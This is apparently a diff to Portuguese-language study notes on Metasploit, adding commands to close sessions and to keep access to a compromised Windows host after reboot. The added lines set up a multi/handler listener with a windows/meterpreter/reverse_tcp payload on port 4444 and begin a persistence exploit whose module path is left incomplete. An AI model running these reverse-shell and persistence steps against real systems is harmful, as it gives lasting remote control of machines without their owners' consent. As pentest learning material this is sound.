@@ -199,9 +199,20 @@ msconsole -r meterpreter.rc  #comando que rodar o meterpreter.rc que criamos de 
 sessions # validar a sessão criada
 sessions 1 # se conectar na sessão criada
 sysinfo #validar a sessão
+exit   #encerrar sessões 
+exit -y   #encerra todas as sessões
 
 #Manter a conexão com o alvo invadido mesmo após a reinicialização
 # Será usado o scrip Persistence
+msfconsole
+use multi/handler 
+set payload windows/meterpreter/reverse_tcp
+show options
+set lhost (ip do kali)
+set lport 4444
+exploit  
+background
+use exploit/windows/                          #exploit que cria um conexão permanente com o host alvo 
 
 
 
